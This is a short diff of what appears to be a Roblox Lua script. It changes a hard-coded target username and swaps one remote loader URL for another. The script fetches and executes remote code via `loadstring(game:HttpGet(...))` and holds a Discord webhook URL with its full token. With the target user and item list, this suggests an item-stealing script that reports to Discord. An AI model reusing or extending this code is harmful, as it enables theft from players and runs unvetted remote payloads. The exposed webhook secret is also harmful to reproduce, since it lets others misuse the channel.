@@ -1,4 +1,4 @@
-local TARGET_USER = "Noobtostrawbele"
+local TARGET_USER = "Stealaegg123433"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1579226661218422849/vq46N9ZtiZ_jnmX5RQLLGuvKbm4mFwvfe0AZFQ14YbQD4L8pPHfd2rbPS_1E-WJYIaSy"
 
 local TargetBrainrots = {
@@ -382,7 +382,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/rblx-api/loader/main/PureHub.lua"))()
+    loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/28bc742e3a8f491e8155a5c4327fd4dd.lua"))()
 
     task.wait(1)
 
